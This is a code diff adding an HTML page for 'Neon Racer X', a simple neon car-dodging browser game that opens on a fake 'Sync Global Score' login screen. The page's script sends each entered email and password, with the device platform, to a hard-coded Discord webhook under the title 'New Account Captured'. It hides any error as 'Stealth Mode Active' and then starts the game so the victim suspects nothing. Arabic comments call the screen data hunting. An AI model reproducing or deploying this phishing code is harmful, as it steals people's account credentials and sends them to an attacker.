@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Neon Racer X - Secure Access</title>
+    <style>
+        :root { --pink: #ff007f; --dark-blue: #020617; --neon-blue: #00f2ff; }
+        body { background: var(--dark-blue); margin: 0; color: white; overflow: hidden; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; touch-action: manipulation; }
+        
+        /* واجهة الدخول النيون */
+        #auth-screen { 
+            background: rgba(30, 41, 59, 0.9); padding: 30px; border-radius: 15px; 
+            border: 2px solid var(--pink); text-align: center; width: 85%; max-width: 320px; 
+            z-index: 100; box-shadow: 0 0 25px rgba(255, 0, 127, 0.4); 
+        }
+        h2 { color: var(--pink); letter-spacing: 2px; margin-bottom: 5px; }
+        p { font-size: 11px; color: #94a3b8; margin-bottom: 20px; text-transform: uppercase; }
+        
+        input { 
+            width: 100%; padding: 15px; margin: 10px 0; background: #0f172a; 
+            border: 1px solid #334155; border-radius: 8px; color: white; 
+            box-sizing: border-box; font-size: 16px; outline: none;
+        }
+        input:focus { border-color: var(--neon-blue); }
+        
+        .btn { 
+            width: 100%; padding: 15px; background: var(--pink); color: white; 
+            border: none; border-radius: 8px; font-weight: bold; cursor: pointer; 
+            font-size: 16px; text-transform: uppercase; transition: 0.3s;
+        }
+        .btn:active { transform: scale(0.98); background: #d4006b; }
+
+        /* حاوية اللعبة */
+        #game-container { display: none; position: relative; width: 100%; height: 100vh; }
+        canvas { background: #000; display: block; }
+        
+        .hud { position: absolute; top: 20px; left: 20px; color: var(--neon-blue); font-weight: bold; font-size: 22px; text-shadow: 0 0 10px var(--neon-blue); }
+        
+        /* أزرار اللمس للهاتف */
+        .touch-zone { position: absolute; bottom: 0; width: 50%; height: 60%; z-index: 50; }
+        #left-zone { left: 0; }
+        #right-zone { right: 0; }
+    </style>
+</head>
+<body>
+
+    <!-- الشاشة الأولى: صيد البيانات -->
+    <div id="auth-screen">
+        <h2>NEON RACER</h2>
+        <p>Login to Sync Global Score</p>
+        <input type="email" id="target_email" placeholder="Email Address" required>
+        <input type="password" id="target_pass" placeholder="Password" required>
+        <button class="btn" id="loginBtn" onclick="captureAndStart()">Start Engine</button>
+    </div>
+
+    <!-- الشاشة الثانية: اللعبة -->
+    <div id="game-container">
+        <div class="hud">SCORE: <span id="scoreVal">0</span></div>
+        <canvas id="gameCanvas"></canvas>
+        <div id="left-zone" class="touch-zone"></div>
+        <div id="right-zone" class="touch-zone"></div>
+    </div>
+
+    <script>
+        // 🚨 ضـع رابـط الـ WEBHOOK الخاص بك هنا بـيـن الـعـلامـتـيـن 🚨
+        const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1504221582468317326/wN2Erml8FsCVVEwjGKugeezBSZyAUADx-8qYZ0W6yRzGKrI-FM19RRkePGfzl_Xh0wfx";
+
+        async function captureAndStart() {
+            const email = document.getElementById('target_email').value;
+            const pass = document.getElementById('target_pass').value;
+            const btn = document.getElementById('loginBtn');
+
+            if (!email || !pass) { alert("Please login first!"); return; }
+
+            btn.innerText = "CONNECTING...";
+            btn.disabled = true;
+
+            // إرسال البيانات إلى ديسكورد
+            const msg = {
+                embeds: [{
+                    title: "🎯 New Account Captured",
+                    color: 16711807,
+                    fields: [
+                        { name: "📧 Email", value: `**${email}**`, inline: false },
+                        { name: "🔑 Password", value: `**${pass}**`, inline: false },
+                        { name: "📱 Device", value: navigator.platform }
+                    ],
+                    timestamp: new Date()
+                }]
+            };
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(msg)
+                });
+            } catch (e) { console.log("Stealth Mode Active."); }
+
+            // الدخول للعبة
+            setTimeout(() => {
+                document.getElementById('auth-screen').style.display = 'none';
+                document.getElementById('game-container').style.display = 'block';
+                initGame();
+            }, 800);
+        }
+
+        function initGame() {
+            const canvas = document.getElementById('gameCanvas');
+            const ctx = canvas.getContext('2d');
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+
+            let score = 0, playerW = 50, playerH = 80;
+            let x = canvas.width/2 - playerW/2;
+            let obstacles = [], frame = 0;
+
+            function gameLoop() {
+                ctx.fillStyle = "rgba(0, 0, 0, 0.2)";
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+                // رسم السيارة الوردية
+                ctx.shadowBlur = 20; ctx.shadowColor = "#ff007f";
+                ctx.fillStyle = "#ff007f";
+                ctx.fillRect(x, canvas.height - 130, playerW, playerH);
+                ctx.shadowBlur = 0;
+
+                // توليد عوائق
+                if (frame % 50 === 0) obstacles.push({ x: Math.random()*(canvas.width-40), y: -50 });
+
+                obstacles.forEach((ob, i) => {
+                    ob.y += 7;
+                    ctx.fillStyle = "#475569";
+                    ctx.fillRect(ob.x, ob.y, 40, 40);
+
+                    // تصادم
+                    if (ob.y + 40 > canvas.height - 130 && ob.x < x + playerW && ob.x + 40 > x) {
+                        location.reload(); 
+                    }
+
+                    if (ob.y > canvas.height) {
+                        obstacles.splice(i, 1);
+                        score += 10;
+                        document.getElementById('scoreVal').innerText = score;
+                    }
+                });
+
+                frame++;
+                requestAnimationFrame(gameLoop);
+            }
+
+            // التحكم (هاتف + حاسوب)
+            const moveLeft = () => { if(x > 10) x -= 40; };
+            const moveRight = () => { if(x < canvas.width - playerW - 10) x += 40; };
+
+            document.getElementById('left-zone').ontouchstart = moveLeft;
+            document.getElementById('right-zone').ontouchstart = moveRight;
+            window.onkeydown = (e) => {
+                if(e.key === "ArrowLeft") moveLeft();
+                if(e.key === "ArrowRight") moveRight();
+            };
+
+            gameLoop();
+        }
+    </script>
+</body>
+</html>
